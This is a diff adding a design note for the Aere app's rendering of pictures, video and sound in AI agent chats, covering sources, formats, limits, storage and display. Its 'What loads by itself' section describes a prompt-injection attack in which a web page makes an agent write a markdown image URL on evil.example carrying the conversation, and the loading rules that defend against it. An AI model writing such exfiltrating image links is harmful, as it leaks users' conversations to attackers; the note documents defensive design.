@@ -1,0 +1,55 @@
+# Pictures, videos and sounds in agent chats (2026-12-25)
+
+Agents can show media in their answers. Before, an answer was text only and everything else an agent handed over was dropped.
+
+## How media arrives
+
+| From | How | Where it shows |
+|---|---|---|
+| Any agent's text | Markdown `![words](address)`: https, `data:`, a file's path (absolute, `~/`, `file:`, or from the chat's folder) | In the answer, under the text it stands in |
+| ACP agents (Claude Code, Antigravity, OpenCode) | `image`, `audio`, `resource_link`, `resource` blocks in `agent_message_chunk` | In the answer |
+| The same blocks in a tool call's `content` | | In the opened step; also in the answer when the step's title says it makes pictures, video or sound (`AgentPaneMediaDesk.makesMedia`) |
+| Codex | `imageGeneration` items; `imageView`; `content` of `mcpToolCall`, `contentItems` of `dynamicToolCall` | In the answer; the rest in the step |
+
+`AgentChatMedia` (AereAgentKit) reads the blocks. Bytes go to a file at once (`AgentPaneMediaDesk.keep`), so a chat never holds them in memory. In the answer's text they stand as `![words](<aere-media:HASH.png>)`.
+
+Formats: png, jpeg, gif, webp, svg, heic, avif, tiff, bmp; mp4, mov, webm; mp3, m4a, wav, aiff, flac, ogg. The bytes decide what a file is, not its label. At most 8 for a step, 40 for an answer, 24 MB for a web picture, 32 MB for bytes an agent sends.
+
+## What loads by itself
+
+An answer is the agent's text, and the agent reads pages that may want something from it. A page can make it write `![](https://evil.example/p.png?q=WHAT-WE-TALKED-ABOUT)`: loading that picture sends the words away. So a web picture loads without a press only when asking for it tells nobody more than they could have learned already:
+
+- The agent got a page of the same site with its own web tool (a completed `fetch` step whose input names the address), and this very address stood in a page it got. It can ask that site for anything already. What a shell printed, a script returned, a search listed, a file holds or one of Aere's tools said doesn't count: the agent can put anything there. A page of another site doesn't count either: it could offer a thousand addresses to choose from.
+- The person let the agent read that site in Aere, wrote the address themselves (outside projects: in a project other agents write messages too), or pressed a picture of that host in this chat.
+- It is on a big public host where the picture's owner doesn't see who asks (`openHosts`, `isOpen`). Never add a host that fetches another address for you (camo, wsrv.nl, i0.wp.com) or that shows how often a picture was seen (Unsplash, Pexels, Imgur). A redirect may only lead to another open host.
+
+A choice says something too, so a chat asks one host by itself for at most 8 pictures (Wikimedia 4: it publishes a count for each picture and day).
+
+With the agents' Strict mode on, only what the person let the agent read or pressed counts. Any other picture is one line with its name and host, and a press shows it and the others of that host. The request itself is a link preview's (`LinkFetcher`): no cookies, no referrer, public addresses only, checked again at every redirect.
+
+Files load by themselves only from the chat's folders, what Aere keeps for the chat, temporary folders, where the agents put pictures they make (`AgentPaneMediaPlaces.agentFolders`), or when a finished step of this chat worked with the file (its `paths`; a file only named in a tool's result doesn't count). A chat in the home folder, or right in Documents, Desktop, Downloads and the like, has no folder of its own: there a file waits for a press. Links are followed first. Anything else isn't even looked at before the press, so naming a file in Documents brings up no question from macOS. A file that isn't there yet is looked for again when a step ends.
+
+Video and sound on the web load nothing before they are played. WebKit then asks for them itself: Aere looks the host up first (never this Mac or its network), but doesn't see where a redirect leads.
+
+A picture over 64 megapixels isn't opened, and one that moves stands still over 4. An SVG that draws itself again and again, or names anything outside itself, isn't opened (`AgentPaneVectorCheck`).
+
+A plan to approve shows its text as written, with no media.
+
+## Kept
+
+`<storage>/Chat Media/<the chat's key>/`: bytes from agents by their hash, web pictures by their address's hash. A chat opened again shows them without asking the web. The bytes are written off the main thread, in order (`writeAll`). They go when the chat, its thread or its project is deleted, after 90 days without a new one, and oldest first past 1 GB (`tidy`, once a launch).
+
+## On screen
+
+One picture stands alone, at most 520 by 400 points and never blown up. Several stand in rows of one height. A picture is looked for when it is within a screen and a half of what the person sees; its row settles (`unfolding`) and keeps the reader's place (`remeasure`). A click opens Quick Look; the menu has Copy, Save As…, Open in New Tab, Show in Finder. A picture that moves plays while it is seen, and stands still with Reduce Motion.
+
+A video or sound plays in its tile in WebKit's own player (`AgentPaneMediaPlayer`): a page without scripts that may load only media, with its own store. One plays at a time, and it stops when its row goes, is folded, or the pane closes.
+
+## Agents know
+
+One line in the instructions of Aere's MCP server for its own chats (`AgentMCPServer.chatShows`), and the description of the `aere-artifacts` skill (Antigravity sees only skill descriptions). Facts, no orders.
+
+## Not yet
+
+- The iPhone app and another Mac's chat: the text says where media belongs, but the bytes don't travel. Both show the name; a web picture opens as a link.
+- Pictures an agent writes as HTML (`<img>`).
